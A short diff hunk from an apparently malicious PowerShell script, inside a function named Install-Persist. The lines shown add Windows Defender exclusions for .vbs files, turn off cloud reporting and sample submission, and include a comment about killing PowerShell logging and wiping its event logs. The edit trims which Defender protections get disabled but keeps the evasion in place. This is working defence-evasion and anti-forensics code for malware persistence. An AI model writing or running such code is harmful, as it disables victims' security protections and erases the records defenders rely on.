@@ -295,7 +295,7 @@ function Install-Persist {
             Add-MpPreference -ExclusionExtension '.vbs' -ErrorAction SilentlyContinue
         } catch {}
         try {
-            Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -DisableIOAVProtection $true -DisableScriptScanning $true -MAPSReporting Disabled -SubmitSamplesConsent 2 -ErrorAction SilentlyContinue
+            Set-MpPreference -MAPSReporting Disabled -SubmitSamplesConsent 2 -ErrorAction SilentlyContinue
         } catch {}
 
         # kill PowerShell logging + wipe its event logs
